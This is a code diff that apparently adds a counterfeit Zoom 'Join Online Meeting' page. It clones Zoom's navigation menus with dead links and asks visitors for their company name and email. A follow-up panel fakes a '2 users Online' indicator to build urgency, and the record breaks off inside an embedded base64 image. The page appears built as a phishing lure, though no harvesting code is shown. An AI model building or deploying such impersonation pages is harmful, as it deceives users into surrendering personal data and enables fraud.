+                                    href="#"
+                                    >Connected Conference Rooms</a
+                                  >
+                                  <p class="productsLinkDesc">
+                                    Conference Room Connector links existing
+                                    rooms to Zoom
+                                  </p>
+                                </div>
+                              </li>
+                              <li class="productSubSection">
+                                <img
+                                  class="topnav-product-icon workplaces"
+                                  src="#"
+                                  alt="Workspaces"
+                                />
+                                <div>
+                                  <a
+                                    role="menuitem"
+                                    tracking-id="headerWebinars"
+                                    tracking-category="NavHeader"
+                                    href="#"
+                                    >Workspaces</a
+                                  >
+                                  <p class="productsLinkDesc">
+                                    Innovative solutions for every space
+                                  </p>
+                                </div>
+                              </li>
+                            </ul>
+                            <hr
+                              role="presentation"
+                              class="mobile-newnav-dropdown-divider"
+                            />
+                          </div>
+                          <div class="main_col third_column">
+                            <div class="mainSection">
+                              <span class="columnTitle font-happy"
+                                >Zoom Events</span
+                              >
+                              <p class="productsDescription">
+                                Solutions to host impactful virtual and hybrid
+                                experiences.
+                              </p>
+                              <p>
+                                <a href="#" id="findASolution"
+                                  >Find a Solution for Every Event</a
+                                >
+                              </p>
+                            </div>
+                            <ul class="productSectionLinks">
+                              <li class="productSubSection">
+                                <img
+                                  class="topnav-product-icon event-platform"
+                                  src="#"
+                                  alt="Event Platform"
+                                />
+                                <div>
+                                  <a
+                                    role="menuitem"
+                                    tracking-id="headerWebinars"
+                                    tracking-category="NavHeader"
+                                    href="#"
+                                    >Event Platform</a
+                                  >
+                                  <p class="productsLinkDesc">
+                                    Host hybrid and virtual events with Zoom
+                                    Events
+                                  </p>
+                                </div>
+                              </li>
+                              <li class="productSubSection">
+                                <img
+                                  class="topnav-product-icon single-session-events"
+                                  src="#"
+                                  alt="Single-Session Events"
+                                />
+                                <div>
+                                  <a
+                                    role="menuitem"
+                                    tracking-id="headerEvents"
+                                    tracking-category="NavHeader"
+                                    href="#"
+                                    >Single-Session Events</a
+                                  >
+                                  <p class="productsLinkDesc">
+                                    Elevate your brand with single session
+                                    events powered by Zoom Sessions
+                                  </p>
+                                </div>
+                              </li>
+                              <li class="productSubSection">
+                                <img
+                                  class="topnav-product-icon online-webinars"
+                                  src="#"
+                                  alt="Online Webinars"
+                                />
+                                <div>
+                                  <a
+                                    role="menuitem"
+                                    tracking-id="headerWebinars"
+                                    tracking-category="NavHeader"
+                                    href="#"
+                                    >Online Webinars</a
+                                  >
+                                  <p class="productsLinkDesc">
+                                    Broadcast at scale with Zoom Webinars
+                                  </p>
+                                </div>
+                              </li>
+                              <li class="productSubSection">
+                                <img
+                                  class="topnav-product-icon community-events"
+                                  src="#"
+                                  alt="Community Events"
+                                />
+                                <div>
+                                  <a
+                                    role="menuitem"
+                                    tracking-id="headerWebinars"
+                                    tracking-category="NavHeader"
+                                    href="#"
+                                    >Community Events</a
+                                  >
+                                  <p class="productsLinkDesc">
+                                    Host and attend classes, group events, and
+                                    more OnZoom
+                                  </p>
+                                </div>
+                              </li>
+                            </ul>
+                            <hr
+                              role="presentation"
+                              class="mobile-newnav-dropdown-divider"
+                            />
+                          </div>
+                          <div class="main_col fourth_column">
+                            <div class="mainSection">
+                              <span class="columnTitle font-happy"
+                                >Zoom Contact Center</span
+                              >
+                              <p class="productsDescription">
+                                An omnichannel cloud solution optimized for
+                                video.
+                              </p>
+                            </div>
+                            <ul class="productSectionLinks">
+                              <li class="productSubSection">
+                                <img
+                                  class="topnav-product-icon cloud-contract-center"
+                                  src="#"
+                                  alt="Cloud Contact Center"
+                                />
+                                <div>
+                                  <a
+                                    role="menuitem"
+                                    tracking-id="headerWebinars"
+                                    tracking-category="NavHeader"
+                                    href="#"
+                                    >Cloud Contact Center</a
+                                  >
+                                  <p class="productsLinkDesc">
+                                    Engage customers with Zoom Contact Center
+                                  </p>
+                                </div>
+                              </li>
+                              <li class="productSubSection">
+                                <img
+                                  class="topnav-product-icon virtual-agent"
+                                  src="#"
+                                  alt="Virtual Agent"
+                                />
+                                <div>
+                                  <a
+                                    role="menuitem"
+                                    tracking-id="headerVirtualAgent"
+                                    tracking-category="NavHeader"
+                                    href="#"
+                                    >Virtual Agent</a
+                                  >
+                                  <p class="productsLinkDesc">
+                                    Deliver intelligent support with
+                                    conversational AI
+                                  </p>
+                                </div>
+                              </li>
+                            </ul>
+                          </div>
+                        </div>
+                      </div>
+                    </li>
+                    <li
+                      role="menuitem"
+                      class="dropdown new-solutions"
+                      id="solutions"
+                      aria-haspopup="true"
+                    >
+                      <button
+                        id="btnNewSolutions"
+                        data-toggle="dropdown"
+                        aria-expanded="false"
+                      >
+                        Solutions<span class="whiteBarArrow arrow"
+                          ><img alt="" src="#"
+                        /></span>
+                      </button>
+                      <div
+                        class="dropdown-menu top-nav-menu-items"
+                        role="menubar"
+                      >
+                        <div class="navBarMenuItems nav-dropdown-menu-contents">
+                          <div class="main_col first_column">
+                            <div class="mainSection">
+                              <span class="columnTitle font-happy"
+                                >Industries</span
+                              >
+                              <p class="solutionsDescription">
+                                Zoom solutions elevate collaboration across
+                                vertical use cases.
+                              </p>
+                              <p>
+                                <a href="#" id="discoverZoom"
+                                  >Discover Zoom Industry Solutions</a
+                                >
+                              </p>
+                            </div>
+                            <ul class="solutionSectionLinks">
+                              <li>
+                                <a
+                                  role="menuitem"
+                                  tracking-id="headerWebinars"
+                                  tracking-category="NavHeader"
+                                  href="#"
+                                  >Education</a
+                                >
+                                <p class="solutionsLinkDesc">
+                                  Enabling exciting new ways to teach, learn,
+                                  and connect globally
+                                </p>
+                              </li>
+                              <li>
+                                <a
+                                  role="menuitem"
+                                  tracking-id="headerWebinars"
+                                  tracking-category="NavHeader"
+                                  href="#"
+                                  >Financial Services</a
+                                >
+                                <p class="solutionsLinkDesc">
+                                  Transforming client engagement and employee
+                                  experiences
+                                </p>
+                              </li>
+                              <li>
+                                <a
+                                  role="menuitem"
+                                  tracking-id="headerWebinars"
+                                  tracking-category="NavHeader"
+                                  href="#"
+                                  >Government</a
+                                >
+                                <p class="solutionsLinkDesc">
+                                  Improving collaboration between agencies,
+                                  ministries, and constituents
+                                </p>
+                              </li>
+                              <li>
+                                <a
+                                  role="menuitem"
+                                  tracking-id="headerWebinars"
+                                  tracking-category="NavHeader"
+                                  href="#"
+                                  >Healthcare</a
+                                >
+                                <p class="solutionsLinkDesc">
+                                  Connecting care, collaboration, and medical
+                                  innovation
+                                </p>
+                              </li>
+                              <li>
+                                <a
+                                  role="menuitem"
+                                  tracking-id="headerWebinars"
+                                  tracking-category="NavHeader"
+                                  href="#"
+                                  >Manufacturing</a
+                                >
+                                <p class="solutionsLinkDesc">
+                                  Real-time communication, anywhere in the world
+                                </p>
+                              </li>
+                              <li>
+                                <a
+                                  role="menuitem"
+                                  tracking-id="headerWebinars"
+                                  tracking-category="NavHeader"
+                                  href="#"
+                                  >Retail</a
+                                >
+                                <p class="solutionsLinkDesc">
+                                  Bridging the in-store and online experiences
+                                </p>
+                              </li>
+                            </ul>
+                            <hr
+                              role="presentation"
+                              class="mobile-newnav-dropdown-divider"
+                            />
+                          </div>
+                          <div class="main_col second_column">
+                            <div class="mainSection">
+                              <span class="columnTitle font-happy"
+                                >Services</span
+                              >
+                              <p class="solutionsDescription">
+                                Expert support and services for all your design,
+                                strategy, implementation, event, and hardware
+                                needs.
+                              </p>
+                            </div>
+                            <ul class="solutionSectionLinks">
+                              <li>
+                                <a
+                                  role="menuitem"
+                                  tracking-id="headerWebinars"
+                                  tracking-category="NavHeader"
+                                  href="#"
+                                  >Global Services</a
+                                >
+                                <p class="solutionsLinkDesc">
+                                  Expert consulting, technical delivery,
+                                  dedicated support, and online event management
+                                </p>
+                              </li>
+                              <li>
+                                <a
+                                  role="menuitem"
+                                  tracking-id="headerWebinars"
+                                  tracking-category="NavHeader"
+                                  href="#"
+                                  >Hardware as a Service</a
+                                >
+                                <p class="solutionsLinkDesc">
+                                  Flexible subscription plans for hardware
+                                </p>
+                              </li>
+                              <li>
+                                <a role="menuitem" href="#"
+                                  >Customer Managed Key</a
+                                >
+                                <p class="solutionsLinkDesc">
+                                  Protect certain data at rest with your own
+                                  encryption keys
+                                </p>
+                              </li>
+                            </ul>
+                            <hr
+                              role="presentation"
+                              class="mobile-newnav-dropdown-divider"
+                            />
+                          </div>
+                          <div class="main_col third_column">
+                            <div class="mainSection">
+                              <span class="columnTitle font-happy"
+                                >Developer Platform</span
+                              >
+                              <p class="solutionsDescription">
+                                An open platform that allows developers to build
+                                Zoom apps and integrations.
+                              </p>
+                            </div>
+                            <ul class="solutionSectionLinks">
+                              <li>
+                                <a
+                                  role="menuitem"
+                                  tracking-id="headerWebinars"
+                                  tracking-category="NavHeader"
+                                  href="#"
+                                  >Marketplace</a
+                                >
+                                <p class="solutionsLinkDesc">
+                                  Explore over 1,500 apps in Zoom App
+                                  Marketplace
+                                </p>
+                              </li>
+                              <li>
+                                <a
+                                  role="menuitem"
+                                  tracking-id="headerWebinars"
+                                  tracking-category="NavHeader"
+                                  href="#"
+                                  >Docs &amp; Guides</a
+                                >
+                                <p class="solutionsLinkDesc">
+                                  Documentation for building on Zoom’s platform
+                                  using APIs, Webhooks, and SDKs
+                                </p>
+                              </li>
+                              <li>
+                                <a
+                                  role="menuitem"
+                                  tracking-id="headerWebinars"
+                                  tracking-category="NavHeader"
+                                  href="#"
+                                  >Developer Tools</a
+                                >
+                                <p class="solutionsLinkDesc">
+                                  Resources that help developers evaluate &amp;
+                                  build with our solutions
+                                </p>
+                              </li>
+                              <li>
+                                <a
+                                  role="menuitem"
+                                  tracking-id="headerWebinars"
+                                  tracking-category="NavHeader"
+                                  href="#"
+                                  >Developer Forum</a
+                                >
+                                <p class="solutionsLinkDesc">
+                                  Post your questions and get help from our
+                                  developer community
+                                </p>
+                              </li>
+                            </ul>
+                            <hr
+                              role="presentation"
+                              class="mobile-newnav-dropdown-divider"
+                            />
+                          </div>
+                          <div class="main_col fourth_column">
+                            <div class="mainSection">
+                              <span class="columnTitle font-happy"
+                                >Partners</span
+                              >
+                              <p class="solutionsDescription">
+                                Zoom Partners bring Zoom’s communications
+                                platform to market through alliance, sales, and
+                                service partnerships.
+                              </p>
+                            </div>
+                            <ul class="solutionSectionLinks">
+                              <li>
+                                <a
+                                  role="menuitem"
+                                  tracking-id="headerWebinars"
+                                  tracking-category="NavHeader"
+                                  href="#"
+                                  >Partner Solutions</a
+                                >
+                                <p class="solutionsLinkDesc">
+                                  Explore Zoom’s technology ecosystem
+                                </p>
+                              </li>
+                              <li>
+                                <a
+                                  role="menuitem"
+                                  tracking-id="headerWebinars"
+                                  tracking-category="NavHeader"
+                                  href="#"
+                                  >Find a Partner</a
+                                >
+                                <p class="solutionsLinkDesc">
+                                  Find a trusted Partner
+                                </p>
+                              </li>
+                              <li>
+                                <a
+                                  role="menuitem"
+                                  tracking-id="headerWebinars"
+                                  tracking-category="NavHeader"
+                                  href="#"
+                                  >Become a Partner</a
+                                >
+                                <p class="solutionsLinkDesc">
+                                  Learn about Zoom’s Partner Programs
+                                </p>
+                              </li>
+                              <li>
+                                <a
+                                  role="menuitem"
+                                  tracking-id="headerWebinars"
+                                  tracking-category="NavHeader"
+                                  href="#"
+                                  >Partner Portal</a
+                                >
+                                <p class="solutionsLinkDesc">
+                                  Access marketing &amp; sales resources
+                                </p>
+                              </li>
+                              <li>
+                                <a
+                                  role="menuitem"
+                                  tracking-id="headerWebinars"
+                                  tracking-category="NavHeader"
+                                  href="#"
+                                  >Partner Learning Center</a
+                                >
+                                <p class="solutionsLinkDesc">
+                                  Log in to the Partner Portal and click 'Learn’
+                                </p>
+                              </li>
+                            </ul>
+                          </div>
+                        </div>
+                      </div>
+                    </li>
+                    <li
+                      role="menuitem"
+                      class="dropdown new-resources"
+                      id="resources"
+                      aria-haspopup="true"
+                    >
+                      <button
+                        id="btnNewResources"
+                        data-toggle="dropdown"
+                        aria-expanded="false"
+                      >
+                        Resources<span class="whiteBarArrow arrow"
+                          ><img alt="" src="#"
+                        /></span>
+                      </button>
+                      <div
+                        class="dropdown-menu top-nav-menu-items"
+                        role="menubar"
+                      >
+                        <div class="navBarMenuItems">
+                          <div class="articleSectionMobile">
+                            <div class="articleSubSectionNew">
+                              <img src="#" />
+                              <div>
+                                <h3 class="desktopView font-happy">
+                                  Download Zoom Client
+                                </h3>
+                                <ul>
+                                  <li>
+                                    <a
+                                      class="mobileAndTabView"
+                                      role="menuitem"
+                                      tracking-id="headerDownload"
+                                      tracking-category="NavHeader"
+                                      href="#"
+                                      target="_blank"
+                                      >Download Zoom Client</a
+                                    >
+                                  </li>
+                                </ul>
+                                <p class="desktopView">
+                                  Keep your Zoom client up to date to access the
+                                  latest features.
+                                </p>
+                                <ul>
+                                  <li>
+                                    <a
+                                      class="desktopView"
+                                      role="menuitem"
+                                      tracking-id="headerDownload"
+                                      tracking-category="NavHeader"
+                                      href="#"
+                                      target="_blank"
+                                      >Download Center</a
+                                    >
+                                  </li>
+                                </ul>
+                              </div>
+                            </div>
+                            <div class="articleSubSectionNew">
+                              <img src="#" alt="Zoom Virtual Backgrounds" />
+                              <div>
+                                <h3 class="desktopView font-happy">
+                                  Zoom Virtual Backgrounds
+                                </h3>
+                                <ul>
+                                  <li>
+                                    <a
+                                      class="mobileAndTabView"
+                                      role="menuitem"
+                                      href="#"
+                                      target="_blank"
+                                      >Zoom Virtual Backgrounds</a
+                                    >
+                                  </li>
+                                </ul>
+                                <p class="desktopView">
+                                  Download hi-res images and animations to
+                                  elevate your next Zoom meeting.
+                                </p>
+                                <ul>
+                                  <li>
+                                    <a
+                                      class="desktopView"
+                                      role="menuitem"
+                                      href="#"
+                                      target="_blank"
+                                      >Browse backgrounds</a
+                                    >
+                                  </li>
+                                </ul>
+                              </div>
+                            </div>
+                          </div>
+                          <div class="nav-dropdown-menu-contents">
+                            <div class="main_col first_column">
+                              <div class="mainSection">
+                                <span class="columnTitle font-happy"
+                                  >Explore</span
+                                >
+                                <p class="resourceDescription">
+                                  Discover new ways to use Zoom solutions to
+                                  power your modern workforce.
+                                </p>
+                              </div>
+                              <ul class="resourceSectionLinks">
+                                <li>
+                                  <a
+                                    role="menuitem"
+                                    tracking-id="headerBlog"
+                                    tracking-category="NavHeader"
+                                    href="#"
+                                    aria-describedby="headerBlog"
+                                    >Zoom Blog</a
+                                  >
+                                </li>
+                                <li><a href="#">Resource Library</a></li>
+                                <li>
+                                  <a
+                                    tracking-id="headerWebinars"
+                                    tracking-category="NavHeader"
+                                    href="#"
+                                    >Webinars &amp; Events</a
+                                  >
+                                </li>
+                                <li>
+                                  <a
+                                    tracking-id="headerStories"
+                                    tracking-category="NavHeader"
+                                    href="#"
+                                    >Customer Stories</a
+                                  >
+                                </li>
+                                <li>
+                                  <a
+                                    role="menuitem"
+                                    tracking-id="headerStories"
+                                    tracking-category="NavHeader"
+                                    href="#"
+                                    >Zoom Trust Center</a
+                                  >
+                                </li>
+                              </ul>
+                              <hr
+                                role="presentation"
+                                class="mobile-newnav-dropdown-divider"
+                              />
+                            </div>
+                            <div class="main_col second_column">
+                              <div class="mainSection">
+                                <span class="columnTitle font-happy"
+                                  >Learn</span
+                                >
+                                <p class="resourceDescription">
+                                  Access expert-led tutorials on Zoom products
+                                  and features.
+                                </p>
+                              </div>
+                              <ul class="resourceSectionLinks">
+                                <li>
+                                  <a
+                                    href="#"
+                                    target="_blank"
+                                    tracking-id="headerLearn"
+                                    tracking-category="NavHeader"
+                                    aria-describedby="headerLearn"
+                                    >Learning Center</a
+                                  >
+                                </li>
+                                <li>
+                                  <a
+                                    tracking-id="headerTutorials"
+                                    tracking-category="NavHeader"
+                                    href="#"
+                                    >How-to Videos</a
+                                  >
+                                </li>
+                              </ul>
+                              <hr
+                                role="presentation"
+                                class="mobile-newnav-dropdown-divider"
+                              />
+                            </div>
+                            <div class="main_col third_column">
+                              <div class="mainSection">
+                                <span class="columnTitle font-happy"
+                                  >Connect</span
+                                >
+                                <p class="resourceDescription">
+                                  Network with other Zoom users, and share your
+                                  own product and industry insights.
+                                </p>
+                              </div>
+                              <ul class="resourceSectionLinks">
+                                <li>
+                                  <a
+                                    href="#"
+                                    tracking-id="headerCommunity"
+                                    tracking-category="NavHeader"
+                                    aria-describedby="headerCommunity"
+                                    >Zoom Community</a
+                                  >
+                                </li>
+                                <li><a href="#">Developer Forum</a></li>
+                                <li><a href="#">Partner Portal</a></li>
+                              </ul>
+                              <hr
+                                role="presentation"
+                                class="mobile-newnav-dropdown-divider"
+                              />
+                            </div>
+                            <div class="main_col fourth_column">
+                              <div class="mainSection">
+                                <span class="columnTitle font-happy"
+                                  >Support</span
+                                >
+                                <p class="resourceDescription">
+                                  Get documentation on deploying, managing, and
+                                  using the Zoom platform.
+                                </p>
+                              </div>
+                              <ul class="resourceSectionLinks">
+                                <li>
+                                  <a
+                                    href="#"
+                                    tracking-id="headerSupport"
+                                    tracking-category="NavHeader"
+                                    aria-describedby="headerSupport"
+                                    >Customer Support</a
+                                  >
+                                </li>
+                                <li><a href="#">Developer Support</a></li>
+                                <li><a href="#">Premier Support</a></li>
+                              </ul>
+                            </div>
+                          </div>
+                          <div class="articleSection">
+                            <div class="articleSubSectionNew">
+                              <img src="#" alt="Download Zoom Client" />
+                              <div>
+                                <h3 class="desktopView font-happy">
+                                  Download Zoom Client
+                                </h3>
+                                <ul>
+                                  <li>
+                                    <a
+                                      class="mobileAndTabView"
+                                      role="menuitem"
+                                      tracking-id="headerDownload"
+                                      tracking-category="NavHeader"
+                                      href="#"
+                                      target="_blank"
+                                      >Download Zoom Client</a
+                                    >
+                                  </li>
+                                </ul>
+                                <p class="desktopView">
+                                  Keep your Zoom client up to date to access the
+                                  latest features.
+                                </p>
+                                <ul>
+                                  <li>
+                                    <a
+                                      class="desktopView"
+                                      tracking-id="headerDownload"
+                                      tracking-category="NavHeader"
+                                      href="#"
+                                      target="_blank"
+                                      >Download Center</a
+                                    >
+                                  </li>
+                                </ul>
+                              </div>
+                            </div>
+                            <div class="articleSubSectionNew">
+                              <img src="#" alt="Zoom Virtual Backgrounds" />
+                              <div>
+                                <h3 class="desktopView font-happy">
+                                  Zoom Virtual Backgrounds
+                                </h3>
+                                <ul>
+                                  <li>
+                                    <a
+                                      class="mobileAndTabView"
+                                      role="menuitem"
+                                      href="#"
+                                      target="_blank"
+                                      >Zoom Virtual Backgrounds</a
+                                    >
+                                  </li>
+                                </ul>
+                                <p class="desktopView">
+                                  Download hi-res images and animations to
+                                  elevate your next Zoom meeting.
+                                </p>
+                                <ul>
+                                  <li>
+                                    <a
+                                      class="desktopView"
+                                      href="#"
+                                      target="_blank"
+                                      >Browse backgrounds</a
+                                    >
+                                  </li>
+                                </ul>
+                              </div>
+                            </div>
+                          </div>
+                        </div>
+                      </div>
+                    </li>
+                    <li role="link">
+                      <a class="top-pricing-new" href="#"
+                        >Plans &amp; Pricing</a
+                      >
+                    </li>
+                  </ul>
+                  <ul
+                    class="nav navbar-nav navbar-right"
+                    role="navigation"
+                    aria-label="meetings"
+                  >
+                    <li role="none">
+                      <a
+                        role="menuitem"
+                        id="btnJoinMeeting"
+                        tracking-id="headerMenuJoin"
+                        tracking-category="NavHeader"
+                        class="hidden-xs joinameeting light"
+                        href="#"
+                        >Join</a
+                      >
+                    </li>
+                    <li role="none">
+                      <div
+                        id="dropdown-hostmeeting"
+                        class="dropdown hidden-xs"
+                        aria-haspopup="true"
+                      >
+                        <a
+                          id="btnLogInHostMeeting"
+                          data-toggle="dropdown"
+                          href="javascript:;"
+                          class="hostmeeting joinHost"
+                          aria-expanded="false"
+                          >Host <span class="arrow"><img alt="" src="#" /></span
+                        ></a>
+                        <ul id="hostMeetingDropdown" class="dropdown-menu">
+                          <li role="none">
+                            <a
+                              role="menuitem"
+                              tracking-id="headerMenuHostVideoOFF"
+                              tracking-category="NavHeader"
+                              href="#"
+                              >With Video Off</a
+                            >
+                          </li>
+                          <li role="none">
+                            <a
+                              role="menuitem"
+                              tracking-id="headerMenuHostVideoON"
+                              tracking-category="NavHeader"
+                              href="#"
+                              >With Video On</a
+                            >
+                          </li>
+                          <li role="none">
+                            <a
+                              role="menuitem"
+                              tracking-id="headerMenuScreenShare"
+                              tracking-category="NavHeader"
+                              href="#"
+                              >Screen Share Only</a
+                            >
+                          </li>
+                        </ul>
+                      </div>
+                    </li>
+                    <li role="none">
+                      <a
+                        id="btnWhiteboards"
+                        tracking-id="headerMenuWhiteboards"
+                        tracking-category="NavHeader"
+                        class="joinameeting light hidden-xs"
+                        href="#"
+                        >Whiteboard</a
+                      >
+                    </li>
+                    <li role="none">
+                      <ul
+                        class="nav navbar-nav visible-xs mobile-newmenu-items"
+                        role="menubar"
+                      >
+                        <li role="none">
+                          <a role="menuitem" href="#" target="_blank"
+                            >Support</a
+                          >
+                        </li>
+                        <li role="button">
+                          <a
+                            role="menuitem"
+                            href="tel:1.888.799.9666"
+                            aria-label="Call 1.888.799.9666"
+                            class="support-phone"
+                            ><span class="mobile-phone"></span>1.888.799.9666</a
+                          >
+                        </li>
+                        <li role="none">
+                          <a role="menuitem" href="#">Request a Demo</a>
+                        </li>
+                      </ul>
+                    </li>
+                    <li></li>
+                    <ul
+                      class="nav navbar-nav visible-xs"
+                      id="mobileButtons"
+                      role="menubar"
+                    ></ul>
+                  </ul>
+                </div>
+              </div>
+            </nav>
+          </div>
+          <div id="header_login" class="hideme">
+            <ul>
+              <li class="visible-xs divider" role="presentation"></li>
+              <li role="none" class="signin">
+                <a class="link-myaccount" href="#">My Account</a>
+              </li>
+            </ul>
+          </div>
+        </div>
+      </div>
+      <main>
+        <div
+          id="content_container"
+          style="min-height: 753px"
+          class="zoom-newcontent"
+        >
+          <div
+            id="content_success_msg"
+            role="alert"
+            aria-live="assertive"
+            class="alert alert-success hideme zoom-newmessage"
+          ></div>
+          <div id="content" class="main-content">
+            <div class="mini-layout" id="join-conf">
+
+
+
+              <!-- the first part of the page showing -->
+
+              <div
+              id="firstpart"
+              class="mini-layout-body"
+            >
+              <div
+                class="page-header-mobile"
+                style="display: block; text-align: center"
+              >
+                <h1 style="font-size: 24px">Join Online Meeting</h1>
+                <div>
+                  <p>Company Name and Email</p>
+                </div>
+              </div>
+              <div class="box">
+                <div class="form-group confno" style="margin-bottom: 16px">
+                  <div class="controls">
+                    <br />
+                    <input
+                    style="width: 100%; height: 50px"
+                    aria-describedby="rule-tip"
+                    id="companyName"
+                    type="text"
+                    class="form-control input-lg confno"
+                    autocomplete="off"
+                    maxlength="80"
+                    placeholder="Enter Company Name"
+                  /><br />
+                    <input
+                      style="width: 100%; height: 50px"
+                      aria-describedby="rule-tip"
+                      id="email"
+                      type="text"
+                      class="form-control input-lg confno"
+                      autocomplete="off"
+                      maxlength="80"
+                      placeholder="Enter Email "
+                    /><br />
+
+                    <div
+                    id="errorMessage"
+                    class="error-message11"
+                    style="display: none"
+                  >
+                    All field is required
+                  </div>
+      
+                  <div
+                    id="errorMessageEmail"
+                    class="error-message11"
+                    style="display: none"
+                  >
+                    Please enter a valid email
+                  </div>
+      
+    
+                    <div id="errorContainer" class="wc-new-syle">
+
+                    </div>
+                  </div>
+                </div>
+                <div class="controls wc-new-syle">
+                  <button
+                    id="submitBtn1"
+                    role="button"
+                    type="button"
+                    style="
+                      height: 56px;
+                      color: white;
+                      line-height: 44px;
+                      width: 100%;
+                      background-color: rgb(14, 113, 235);
+                      opacity: 1;
+                      border-color: rgb(14, 113, 235);
+                      color: rgb(255, 255, 255);
+                    "
+                    class="btn btn-primary user submit"
+                  >
+                    Join Meeting
+                  </button>
+                </div>
+              </div>
+            </div>
+
+
+
+
+
+
+
+
+              <!-- showing 2 user online part -->
+
+              <div id="joinpart" style="display: none" class="mini-layout-body">
+                <div class="HiddenText">
+                  <a id="the-main-content" tabindex="-1"></a>
+                </div>
+                <div class="page-header" style="text-align: center">
+                  <h1 style="font-size: 24px">Join Online Meeting</h1>
+                  <p>
+                    Welcome <span id="companyNameSecond"></span>, You have been
+                    invited to join a meeting
+                  </p>
+                  <div
+                    style="
+                      display: flex;
+                      align-items: center;
+                      justify-content: center;
+                    "
+                  >
+                    <p style="margin-right: 5px">2 users Online</p>
+                    <div style="margin-left: 5px" class="online-indicator">
+                      <span class="blink"></span>
+                    </div>
+                  </div>
+                </div>
+                <div class="box" style="display: flex; align-items: center">
+                  <form
+                    id="join-form"
+                    class="form-vertical"
+                    action="javascript:;"
+                    style="align-self: center; width: 100%"
+                  >
+                    <input type="hidden" id="name-picked" value="yaga" /><input
+                      type="hidden"
+                      id="email-picked"
+                    />
+                    <div class="form-group confno" style="margin-bottom: 16px">
+                      <div
+                        class="controls"
+                        style="
+                          text-align: center;
+                          display: flex;
+                          justify-content: space-evenly;
+                        "
+                      >
+                        <div style="display: flex; flex-direction: column">
+                          <img
+                            src="data:image/jpeg;base64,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